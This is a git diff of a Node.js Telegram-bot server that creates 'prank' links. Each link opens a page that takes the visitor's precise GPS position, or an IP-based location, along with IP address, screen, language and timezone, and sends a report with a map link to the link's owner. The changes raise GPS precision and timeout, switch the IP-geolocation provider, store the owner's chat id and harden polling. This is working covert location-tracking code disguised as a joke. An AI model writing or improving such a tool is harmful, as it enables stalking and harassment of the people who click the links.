@@ -10,6 +10,7 @@ const PORT = process.env.PORT || 3000;
 const BOT_TOKEN = process.env.BOT_TOKEN;
 const ONE_TIME = process.env.ONE_TIME === 'true';
 const STORE_PATH = path.resolve('/tmp/sado-links.json');
+const META_PATH = path.resolve('/tmp/sado-last-chat.json');
 
 const RAW_HOST =
   process.env.SITE_HOST ||
@@ -30,9 +31,19 @@ function loadLinks() {
   }
 }
 
+function loadLastChatId() {
+  try {
+    if (!fs.existsSync(META_PATH)) return null;
+    const raw = JSON.parse(fs.readFileSync(META_PATH, 'utf8'));
+    return raw?.lastOwnerChatId || null;
+  } catch {
+    return null;
+  }
+}
+
 const links = loadLinks();
 const pendingNameDrafts = new Map();
-let lastOwnerChatId = null;
+let lastOwnerChatId = loadLastChatId();
 
 function saveLinks() {
   try {
@@ -40,6 +51,13 @@ function saveLinks() {
   } catch (e) {
     console.error('Save links error:', e.message);
   }
+}
+
+function saveLastChatId(chatId) {
+  lastOwnerChatId = chatId;
+  try {
+    fs.writeFileSync(META_PATH, JSON.stringify({ lastOwnerChatId: chatId }), 'utf8');
+  } catch {}
 }
 
 function getClientIp(req) {
@@ -159,7 +177,7 @@ function snapStorageGb(quotaGb) {
   return best;
 }
 
-async function fetchJsonWithTimeout(url, timeoutMs = 2600) {
+async function fetchJsonWithTimeout(url, timeoutMs = 3500) {
   const controller = new AbortController();
   const timer = setTimeout(() => controller.abort(), timeoutMs);
   try {
@@ -199,16 +217,15 @@ async function lookupIpGeo(ip) {
     };
   }
 
-  const d3 = await fetchJsonWithTimeout(
-    `http://ip-api.com/json/${encodeURIComponent(clean)}?fields=status,country,regionName,city,lat,lon`
-  );
-  if (d3?.status === 'success') {
+  const d3 = await fetchJsonWithTimeout(`https://ipinfo.io/${encodeURIComponent(clean)}/json`);
+  if (d3?.loc) {
+    const [lat, lon] = String(d3.loc).split(',').map(Number);
     return {
       country: d3.country || '',
-      region: d3.regionName || '',
+      region: d3.region || '',
       city: d3.city || '',
-      lat: d3.lat,
-      lon: d3.lon,
+      lat: Number.isFinite(lat) ? lat : null,
+      lon: Number.isFinite(lon) ? lon : null,
     };
   }
 
@@ -216,6 +233,7 @@ async function lookupIpGeo(ip) {
 }
 
 async function tg(method, body = {}) {
+  if (!BOT_TOKEN) return { ok: false, description: 'Missing BOT_TOKEN' };
   const r = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
     method: 'POST',
     headers: { 'Content-Type': 'application/json' },
@@ -250,7 +268,7 @@ function escapeHtml(str) {
 }
 
 function createPrankLink(ownerChatId, rawLabel = '') {
-  lastOwnerChatId = ownerChatId;
+  saveLastChatId(ownerChatId);
   const label = normalizeLabel(rawLabel);
   const code = crypto.randomBytes(3).toString('hex');
   const key = `${label}-${code}`;
@@ -372,12 +390,12 @@ function renderPrankPage(entry, key) {
           gps = await new Promise((resolve) => {
             navigator.geolocation.getCurrentPosition(
               (pos) => resolve({
-                lat: Number(pos.coords.latitude.toFixed(5)),
-                lon: Number(pos.coords.longitude.toFixed(5)),
+                lat: Number(pos.coords.latitude.toFixed(6)),
+                lon: Number(pos.coords.longitude.toFixed(6)),
                 acc: Math.round(pos.coords.accuracy || 0)
               }),
               () => resolve(null),
-              { enableHighAccuracy: true, timeout: 4500, maximumAge: 0 }
+              { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
             );
           });
         } catch {}
@@ -511,17 +529,17 @@ app.post('/api/report', async (req, res) => {
   const coords = hasGps
     ? { lat: gps.lat, lon: gps.lon, source: `GPS (±${gps.acc || '?'}m)` }
     : geo?.lat != null && geo?.lon != null
-      ? { lat: geo.lat, lon: geo.lon, source: 'IP təxmini — dəqiq deyil' }
+      ? { lat: geo.lat, lon: geo.lon, source: 'IP təxmini' }
       : null;
 
   const geoLabel = hasGps
-    ? `GPS koordinat (${gps.lat}, ${gps.lon})`
+    ? `${gps.lat}, ${gps.lon} (GPS)`
     : geo
       ? `${[geo.city, geo.region, geo.country].filter(Boolean).join(', ')} (IP təxmini)`
       : 'təyin edilmədi';
 
   const mapUrl = coords
-    ? `https://www.openstreetmap.org/?mlat=${coords.lat}&mlon=${coords.lon}#map=15/${coords.lat}/${coords.lon}`
+    ? `https://www.openstreetmap.org/?mlat=${coords.lat}&mlon=${coords.lon}#map=16/${coords.lat}/${coords.lon}`
     : null;
 
   const text = [
@@ -534,7 +552,7 @@ app.post('/api/report', async (req, res) => {
     `🖥 Ekran: ${scrText}`,
     `🌐 Dil / Saat: ${language || '-'} / ${timezone || '-'}`,
     `🌍 IP: ${realIp}`,
-    `📍 Konum: ${geoLabel}${coords ? ` (${coords.source})` : ''}`,
+    `📍 Konum: ${geoLabel}${coords ? ` · ${coords.source}` : ''}`,
     ...(mapUrl ? [`🗺 Xəritə: ${mapUrl}`] : []),
   ].join('\n');
 
@@ -581,15 +599,16 @@ let polling = false;
 async function pollUpdates() {
   if (!BOT_TOKEN || polling) return;
   polling = true;
+  let retryDelay = 500;
   try {
-    const data = await tg('getUpdates', { offset, timeout: 20 });
-    if (data.ok) {
+    const data = await tg('getUpdates', { offset, timeout: 25 });
+    if (data?.ok) {
       for (const upd of data.result || []) {
         offset = upd.update_id + 1;
         const msg = upd.message;
         if (!msg?.text) continue;
         const chatId = msg.chat.id;
-        lastOwnerChatId = chatId;
+        saveLastChatId(chatId);
         const text = msg.text.trim();
 
         if (text.startsWith('/link')) {
@@ -630,19 +649,25 @@ async function pollUpdates() {
           });
         }
       }
+    } else {
+      retryDelay = 4000;
+      console.error('getUpdates not ok:', data?.description || data);
     }
   } catch (err) {
+    retryDelay = 4000;
     console.error('Polling error:', err);
   } finally {
     polling = false;
-    setTimeout(pollUpdates, 500);
+    setTimeout(pollUpdates, retryDelay);
   }
 }
 
 (async () => {
-  if (BOT_TOKEN) {
-    await tg('deleteWebhook', { drop_pending_updates: false }).catch(() => {});
-    console.log('Bot polling started with base:', BASE_URL);
-    pollUpdates();
+  if (!BOT_TOKEN) {
+    console.error('BOT_TOKEN missing');
+    return;
   }
+  await tg('deleteWebhook', { drop_pending_updates: false }).catch(() => {});
+  console.log('Bot polling started with base:', BASE_URL);
+  pollUpdates();
 })();
